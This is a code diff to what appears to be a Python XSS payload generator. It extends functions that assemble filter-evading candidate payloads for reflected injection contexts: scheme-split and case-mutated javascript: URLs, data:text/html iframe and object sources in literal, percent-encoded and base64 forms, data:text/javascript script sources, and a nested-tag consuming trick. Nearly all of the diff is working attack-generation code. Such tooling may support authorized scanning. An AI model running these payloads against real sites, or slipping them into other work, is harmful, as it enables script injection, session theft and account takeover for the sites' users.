@@ -7,14 +7,18 @@ exact candidate emission order, efficiency gating, and case-library references.
 """
 from __future__ import annotations
 
+import base64
 import re
 from typing import Any, Callable, Iterable
+from urllib.parse import quote as urlquote
 
 from .constants import (
     DIALOG_FUNCS,
     GEN_EV,
     INNER_QUOTE_CTXS,
-     SINK_FALLBACK_FUNCS,
+    JAVA_SPLIT_PROTOS,
+    RAWTEXT_TRICK_TAGS,
+    SINK_FALLBACK_FUNCS,
     TAG_HANDLERS,
 )
 from .obfuscators import (
@@ -339,12 +343,19 @@ def _compose_html(state: ComposeState) -> None:
             elif (
                 not state.space_ok
                 and state.slash_ok
-                and kw.get(f"{tag}_tag", True)
+                and kw.get(deps[0], True)
                 and kw.get(ev, True)
             ):
-                s_extra = "src" if extra == "src=x" else extra
+                s_extras = [
+                    "src" if p == "src=x" else p for p in extra.split()
+                ]
                 for fn in [f for f in hfuncs if " " not in f][:fn_cap]:
-                    parts = [f"<{tag}", s_extra, marker, f"{ev}={fn}>"]
+                    parts = [
+                        f"<{tag}",
+                        *s_extras,
+                        marker,
+                        f"{ev}={fn}>",
+                    ]
                     _add_candidate(
                         state,
                         "/".join(p for p in parts if p),
@@ -361,9 +372,16 @@ def _compose_html(state: ComposeState) -> None:
                     if not d.startswith("pair_")
                 )
                 if not atom_blocked and state.slash_ok:
-                    s_extra = "src" if extra == "src=x" else extra
+                    s_extras = [
+                        "src" if p == "src=x" else p for p in extra.split()
+                    ]
                     for fn in [f for f in hfuncs if " " not in f][:fn_cap]:
-                        parts = [f"<{tag}", s_extra, marker, f"{ev}={fn}>"]
+                        parts = [
+                            f"<{tag}",
+                            *s_extras,
+                            marker,
+                            f"{ev}={fn}>",
+                        ]
                         _add_candidate(
                             state,
                             "/".join(p for p in parts if p),
@@ -372,7 +390,7 @@ def _compose_html(state: ComposeState) -> None:
                         )
                 for s in rsplit[:2]:
                     tag_atom = (
-                        _fix_atom(state, tag + "_tag", "<" + tag, s)
+                        _fix_atom(state, deps[0], "<" + tag, s)
                         if atom_blocked
                         else split_str("<" + tag, s)
                     )
@@ -455,6 +473,70 @@ def _compose_html(state: ComposeState) -> None:
                     state,
                     f'<a {marker} href="JaVaScRiPt:{fn}">XSS</a>',
                     "case-mutated javascript: href",
+                    "protocol",
+                )
+        if not kw.get("javascript_proto", True):
+            for key, proto in JAVA_SPLIT_PROTOS:
+                if not kw.get(key, True):
+                    continue
+                for fn in jfuncs[:fn_cap]:
+                    _add_candidate(
+                        state,
+                        f'<a {marker} href="{proto}{fn}">XSS</a>',
+                        f"scheme-split javascript: href ({key})",
+                        "protocol",
+                    )
+        if state.kw.get("data_html", True):
+            # `data:text/html` inside iframe/object src executes as a nested
+            # browsing context — the inner markup can be literal (needs
+            # tags_ok), percent-encoded (double_url_lt = `%` unmangled), or
+            # base64 (semicolon channel) to evade needle filters on `<svg`.
+            if kw.get("iframe_tag", True):
+                for fn in hfuncs[:fn_cap]:
+                    _add_candidate(
+                        state,
+                        f'<iframe {marker} src="data:text/html,'
+                        f"<svg onload={fn}>\"></iframe>",
+                        "data:text/html iframe src",
+                        "protocol",
+                    )
+                    if kw.get("double_url_lt", True):
+                        inner_pct = urlquote(
+                            f"<svg onload={fn}>", safe="()'`"
+                        )
+                        _add_candidate(
+                            state,
+                            f'<iframe {marker} src="data:text/html,'
+                            f'{inner_pct}"></iframe>',
+                            "data:text/html percent-encoded iframe src",
+                            "protocol",
+                        )
+                    if kw.get("semicolon", True):
+                        inner_b64 = base64.b64encode(
+                            f"<svg onload={fn}>".encode()
+                        ).decode()
+                        _add_candidate(
+                            state,
+                            f'<iframe {marker} src="data:text/html;base64,'
+                            f'{inner_b64}"></iframe>',
+                            "data:text/html base64 iframe src",
+                            "protocol",
+                        )
+            if kw.get("object_tag", True):
+                for fn in hfuncs[:fn_cap]:
+                    _add_candidate(
+                        state,
+                        f'<object {marker} data="data:text/html,'
+                        f"<svg onload={fn}>\"></object>",
+                        "data:text/html object data",
+                        "protocol",
+                    )
+        if state.kw.get("data_js", True) and state.script_ok:
+            for fn in jfuncs[:fn_cap]:
+                _add_candidate(
+                    state,
+                    f'<script {marker} src="data:text/javascript,{fn}"></script>',
+                    "data:text/javascript script src",
                     "protocol",
                 )
         jfns = jfuncs[:fn_cap] or (
@@ -542,9 +624,16 @@ def _compose_html(state: ComposeState) -> None:
                 and _name_ok(deps[0])
                 and kw.get(ev, True)
             ):
-                s_extra = "src" if extra == "src=x" else extra
+                s_extras = [
+                    "src" if p == "src=x" else p for p in extra.split()
+                ]
                 for fn in [f for f in hfuncs if " " not in f][:fn_cap]:
-                    parts = [f"<{tag}", s_extra, marker, f"{ev}={fn}//"]
+                    parts = [
+                        f"<{tag}",
+                        *s_extras,
+                        marker,
+                        f"{ev}={fn}//",
+                    ]
                     _add_candidate(
                         state,
                         "/".join(p for p in parts if p),
@@ -607,13 +696,15 @@ def _compose_attr(state: ComposeState) -> None:
                         "breakout_tag",
                     )
         if not state.space_ok and state.slash_ok:
-            for tag, ev, extra, _deps in TAG_HANDLERS:
-                if kw.get(f"{tag}_tag", True) and kw.get(ev, True):
-                    s_extra = "src" if extra == "src=x" else extra
+            for tag, ev, extra, deps in TAG_HANDLERS:
+                if kw.get(deps[0], True) and kw.get(ev, True):
+                    s_extras = [
+                        "src" if p == "src=x" else p for p in extra.split()
+                    ]
                     for fn in [f for f in hfuncs if " " not in f][:fn_cap]:
                         parts = [
                             f"{quote}><{tag}",
-                            s_extra,
+                            *s_extras,
                             marker,
                             f"{ev}={fn}>",
                         ]
@@ -728,6 +819,63 @@ def _compose_attr_url(state: ComposeState) -> None:
                 "case-mutated javascript: URL direct",
                 "protocol",
             )
+    if not state.kw.get("javascript_proto", True):
+        # Raw TAB/LF spellings only parse inside a *quoted* attribute value —
+        # whitespace terminates unquoted values before the URL ever forms.
+        quoted = bool(state.quote)
+        for key, proto in JAVA_SPLIT_PROTOS:
+            if not state.kw.get(key, True) or (
+                key.startswith("java_raw") and not quoted
+            ):
+                continue
+            for fn in state.jfuncs[:fn_cap]:
+                _add_candidate(
+                    state,
+                    f"{proto}{fn}/*{marker}*/",
+                    f"scheme-split javascript: URL direct ({key})",
+                    "protocol",
+                )
+    # `data:text/html` executes only inside iframe/object/frame `src` (and
+    # `data:` on <object data=>) — top-level `data:` navigation is
+    # engine-blocked, so href/action/DOM `location=` sinks never get these.
+    if not state.dom_url_sink:
+        embed_ok = state.url_tag in ("", "iframe", "object", "frame")
+        if state.kw.get("data_html", True) and embed_ok:
+            for fn in state.hfuncs[:fn_cap]:
+                inner = f"<svg {marker} onload={fn}>"
+                if state.tags_ok:
+                    _add_candidate(
+                        state,
+                        f"data:text/html,{inner}",
+                        "data:text/html iframe URL",
+                        "protocol",
+                    )
+                if state.kw.get("double_url_lt", True):
+                    _add_candidate(
+                        state,
+                        "data:text/html," + urlquote(inner, safe="()'`"),
+                        "data:text/html percent-encoded iframe URL",
+                        "protocol",
+                    )
+                if state.kw.get("semicolon", True):
+                    _add_candidate(
+                        state,
+                        "data:text/html;base64,"
+                        + base64.b64encode(inner.encode()).decode(),
+                        "data:text/html base64 iframe URL",
+                        "protocol",
+                    )
+        if state.kw.get("data_js", True) and state.url_tag in (
+            "",
+            "script",
+        ):
+            for fn in state.jfuncs[:fn_cap]:
+                _add_candidate(
+                    state,
+                    f"data:text/javascript,{fn}/*{marker}*/",
+                    "data:text/javascript script src URL",
+                    "protocol",
+                )
 
 
 def _compose_attr_srcdoc(state: ComposeState) -> None:
@@ -1095,12 +1243,18 @@ def _compose_consuming(state: ComposeState) -> None:
                         f"{tag} close + img onerror",
                         "tag_breakout",
                     )
-                    _add_candidate(
-                        state,
-                        f'<{tag}><img title="{marker}</{tag}><img src onerror={fn}>"></{tag}>',
-                        f"{tag} consuming-tag trick",
-                        "comment_break",
-                    )
+                    # The nested-consuming trick relies on the container's
+                    # contents being rawtext: the `</{tag}>` inside the
+                    # injected title text must still terminate the element.
+                    # `<template>` contents are a real inert DOM, so the
+                    # trick never works there (plain close+inject does).
+                    if tag in RAWTEXT_TRICK_TAGS:
+                        _add_candidate(
+                            state,
+                            f'<{tag}><img title="{marker}</{tag}><img src onerror={fn}>"></{tag}>',
+                            f"{tag} consuming-tag trick",
+                            "comment_break",
+                        )
 
 
 def _compose_comment(state: ComposeState) -> None:
@@ -1160,6 +1314,9 @@ def compose(
     js_breakout: str = "",
     deny: bool = False,
     letter_stripper: bool = False,
+    url_tag: str = "",
+    url_attr: str = "",
+    dom_url_sink: bool = False,
 ) -> list[dict[str, Any]]:
     """Assemble candidate payloads from grammar primitives for a reflection context."""
     kw_dict = kw or {}
@@ -1178,6 +1335,9 @@ def compose(
         js_breakout=js_breakout,
         deny=deny,
         letter_stripper=letter_stripper,
+        url_tag=url_tag,
+        url_attr=url_attr,
+        dom_url_sink=dom_url_sink,
     )
 
     state.tags_ok = usable("<", scores) and usable(">", scores)
